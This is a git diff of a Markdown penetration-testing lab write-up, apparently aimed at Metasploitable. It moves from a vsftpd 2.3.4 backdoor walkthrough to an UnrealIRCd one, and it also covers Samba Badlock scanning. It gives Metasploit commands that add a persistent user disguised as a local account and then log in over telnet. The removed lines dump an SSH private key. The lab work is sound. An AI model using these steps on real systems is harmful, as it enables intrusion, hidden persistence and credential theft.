@@ -162,13 +162,13 @@ An attacker could take complete control of the server, using only a publicly ava
   <img src="./Samba_Badlock_Screenshots/Nessus_Scan_Results.png" alt="Nessus Scan Results" width="900" />
 </p>
 
-1.2. Select the ` Samba Badlock Vulnerability ` in the scan results and observe all key details including the Description, SMB Version, Risk Information, and Vulnerability Information.
+- Select the ` Samba Badlock Vulnerability ` in the scan results and observe all key details including the Description, SMB Version, Risk Information, and Vulnerability Information.
   
   <p align="center">
   <img src="./Samba_Badlock_Screenshots/Samba_Badlock_Vulnerability_Details.png" alt="Samba Badlock Vulnerability Details" width="900" />
 </p>
 
-1.3. Launch Metasploit Framework and find a Samba version scanner to identify the version information of the Samba service running on the machine.
+- Launch Metasploit Framework and find a Samba version scanner to identify the version information of the Samba service running on the machine.
    ```bash
    Terminal Commands:
    
@@ -189,7 +189,7 @@ An attacker could take complete control of the server, using only a publicly ava
   <img src="./Samba_Badlock_Screenshots/SMB_Version_Scan.png" alt="SMB Version Scan" width="900" />
 </p>
 
-1.4. Execute an `smbclient` command to list the shared folders and services available on the remote SMB server without requiring a password, to identify the Samba version
+- Execute an `smbclient` command to list the shared folders and services available on the remote SMB server without requiring a password, to identify the Samba version
    ```bash
    Terminal Commands:
    
@@ -308,54 +308,81 @@ The machine uses an outdated version of the UnrealIRCd service that contains an 
   <img src="./UnrealIRCd/Nmap_Port_&_Sevice_Scan.png" alt="Nmap Scan Results" width="900" />
 </p>
    
-2. **Weaponisation:** Launch Metasploit Framework and find the `vsftpd_234_backdoor` exploit.
+2. **Weaponisation:** Launch Metasploit and find an `UnrealIRCd` exploit.
    ```bash
    Terminal Commands:
    
-   i.   msfconsole
-   ii.  search vsftpd
+   i.  msfconsole
+   ii. search UnrealIRCd
 
    Notes:
    
-   - Note the publicly available Backdoor Command Execution Exploit for vsftpd 2.3.4
+   - Note the publicly available Backdoor Command Execution Exploit for UnrealIRCd on Metasploit
    ```
    <p align="center">
-    <img src="./vsftpd_Screenshots/Finding_vsftpd_exploit_on_Metasploit_Framework.png" alt="Metasploit Framework" width="900" />
+    <img src="./UnrealIRCd/UnrealIRCd_Metasploit_Exploit.png" alt="Metasploit Framework" width="900" />
 </p>
 
-3. **Exploitation:** Use the available `vsftpd_234_backdoor` module, and set the necessary parameters for execution, execute the exploit.
-    ```bash
+- Set the necessary parameters for the module
+  
+   ```bash
+   Terminal Commands:
+         
+   i.  use 0
+   ii. set RHOSTS <Target Machine IP>
+      
+   ``` 
+   <p align="center">
+    <img src="./UnrealIRCd/Use_Exploit_&_Set_Remote_Host_Parameter.png" alt="Use_Exploit_&_Set_Parameters" width="900" />
+</p>
+
+- Find and use `UserAdd` Payload to create a persistent user on the target machine.
+  ```bash
+  Terminal Commands:
+
+  i.   show payloads
+  ii.  set payload 324                (set the useradd payload for the exploit, instead of a remote shell)
+  iii. set USER support               (change the name of the user to a username that resembles a local linux username)
+
+  Notes:
+
+  - The UserAdd payload allows us to add a persistent user on the machine through the backdoor vulnerability, without opening a remote shell.
+  ```
+<p align="center">
+   <img src="./UnrealIRCd/Search_for_Compatible_UnrealIRCd_Payloads.png" alt="Search_for_Compatible_UnrealIRCd_Payloads" width="900" />
+</p>
+  <p align="center">
+    <img src="./UnrealIRCd/Find_UserAdd_Payload.png" alt="Find_UserAdd_Payload" width="900" />
+</p>
+  <p align="center">
+    <img src="./UnrealIRCd/Set_UserAdd_Payload_&_Payload_Parameters.png" alt="Set_UserAdd_Payload" width="900" />
+</p>
+
+3. **Exploitation:** Execute the available `UnrealIRCd` exploit, with all necessary parameters and payloads set.
+
+  ```bash
    Terminal Commands:
    
-   i.    use 1
-   ii.   set RHOSTS <Target Machine IP>
-   iii.  set LHOST <Attacker Machine IP>
-   iv.   run
+   i. run
 
    Notes:
    
-   - Observe that the backdoor exploit triggers the vulnerability in vsftpd that creates a session for the attacker and grants shell access, allowing for command execution on the target machine.
-   ```
+   - Observe that the backdoor exploit triggers the vulnerability in that creates a persistent user for the attacker, allowing for command execution on the target machine.
+  ``` 
    <p align="center">
-    <img src="./vsftpd_Screenshots/Use_of_vsftpd_234_backdoor_exploit.png" alt="Nmap Scan Results" width="900" />
+    <img src="./UnrealIRCd/Run_UnrealIRCd_Exploit.png" alt="Run_UnrealIRCd_Exploit" width="900" />
 </p>
     
-4. **Post Exploitation:** Use the available reverse shell to navigate the machine file system, find and enumerate sensitive user or system data.
+4. **Post Exploitation:** Connect to the metasploiatble remotely with telnet and login using the persistent user account credentials configured earlier.
     ```bash
    Terminal Commands:
    
-   i.    ls
-   ii.   pwd
-   iii.  cd /home/msfadmin 
-   iv.   ls .ssh
-   v.    cat .ssh/id_rsa         (Dump ssh private key)
+   i.  telnet <Target Machine IP>
+   ii. whoami  
    ```
+   
    <p align="center">
-    <img src="./vsftpd_Screenshots/File_system_enumeration.png" alt="File System Enumeration" width="900" />
-     
-    <img src="./vsftpd_Screenshots/Sensitive_ssh_file_enumeration.png" alt="File Enumeration" width="900" />
-
-    <img src="./vsftpd_Screenshots/Dumping_ssh_private_key.png" alt="Credential Dump" width="900" />
+    <img src="./UnrealIRCd/Connect_To_Vulnerable_Server_With_Persistence_Account.png" alt="File System Enumeration" width="900" />
 </p>
     
 ### `$ Business Impact:`
